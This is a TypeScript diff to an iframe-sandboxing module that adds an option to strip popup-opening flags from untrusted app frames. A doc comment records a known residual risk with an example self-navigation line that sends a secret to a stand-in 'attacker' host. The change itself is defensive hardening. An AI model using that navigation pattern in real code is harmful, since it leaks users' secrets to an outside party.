@@ -49,8 +49,24 @@ const APP_ALLOW_BASELINE =
 // denies the WebRTC/getUserMedia surfaces. A strict subset of the baseline.
 const APP_ALLOW_M3 = "";
 
-const sandboxAttrFor = (stance?: FrameStance): string =>
-  stance === "M3" ? APP_SANDBOX_M3 : APP_SANDBOX_BASELINE;
+// The flags that let a frame open another browsing context. `denyPopups` removes
+// them whatever the stance is.
+const POPUP_FLAGS: ReadonlySet<string> = new Set([
+  "allow-popups",
+  "allow-popups-to-escape-sandbox",
+  "allow-presentation",
+]);
+
+const withoutPopupFlags = (sandbox: string): string =>
+  sandbox
+    .split(/\s+/)
+    .filter((flag) => flag && !POPUP_FLAGS.has(flag.toLowerCase()))
+    .join(" ");
+
+const sandboxAttrFor = (stance?: FrameStance, denyPopups?: boolean): string => {
+  const flags = stance === "M3" ? APP_SANDBOX_M3 : APP_SANDBOX_BASELINE;
+  return denyPopups ? withoutPopupFlags(flags) : flags;
+};
 const allowAttrFor = (stance?: FrameStance): string =>
   stance === "M3" ? APP_ALLOW_M3 : APP_ALLOW_BASELINE;
 
@@ -68,7 +84,8 @@ export function assertOpaqueOrigin(iframe: HTMLIFrameElement): void {
 /**
  * Create an opaque-origin sandboxed iframe for running untrusted app code. `stance`
  * (R3-195) selects the M3-hardened sandbox/allow attributes for a stranger app;
- * absent/M0–M2 emits the exact baseline.
+ * absent/M0–M2 emits the exact baseline. `denyPopups` leaves out the flags that open
+ * another browsing context, under any stance. It only ever removes flags.
  *
  * SELF-NAVIGATION RESIDUAL (booked, do NOT claim closed — §G1a / TRUST_MODES §6 /
  * finding C1): an M3 frame can still `location = "https://attacker/?d=<secret>"`
@@ -81,9 +98,10 @@ export function assertOpaqueOrigin(iframe: HTMLIFrameElement): void {
 export function createSandboxedIframe(
   doc: Document = document,
   stance?: FrameStance,
+  denyPopups?: boolean,
 ): HTMLIFrameElement {
   const iframe = doc.createElement("iframe");
-  iframe.setAttribute("sandbox", sandboxAttrFor(stance));
+  iframe.setAttribute("sandbox", sandboxAttrFor(stance, denyPopups));
   iframe.setAttribute("allow", allowAttrFor(stance));
   assertOpaqueOrigin(iframe);
   return iframe;
@@ -93,15 +111,20 @@ export function createSandboxedIframe(
  * Ensure a (possibly externally-provided) app iframe is opaque-origin: set the
  * sandbox/allow attributes if absent, then assert no `allow-same-origin`. Use
  * this for the case where a host passes in its own iframe element. `stance` selects
- * the M3-hardened attributes when this factory is the one setting them.
+ * the M3-hardened attributes when this factory is the one setting them. `denyPopups`
+ * also applies to an attribute that the host set itself.
  */
 export function ensureSandboxed(
   iframe: HTMLIFrameElement,
   stance?: FrameStance,
+  denyPopups?: boolean,
 ): void {
-  if (!iframe.getAttribute("sandbox")) {
-    iframe.setAttribute("sandbox", sandboxAttrFor(stance));
+  const existing = iframe.getAttribute("sandbox");
+  if (!existing) {
+    iframe.setAttribute("sandbox", sandboxAttrFor(stance, denyPopups));
     iframe.setAttribute("allow", allowAttrFor(stance));
+  } else if (denyPopups) {
+    iframe.setAttribute("sandbox", withoutPopupFlags(existing));
   }
   assertOpaqueOrigin(iframe);
 }
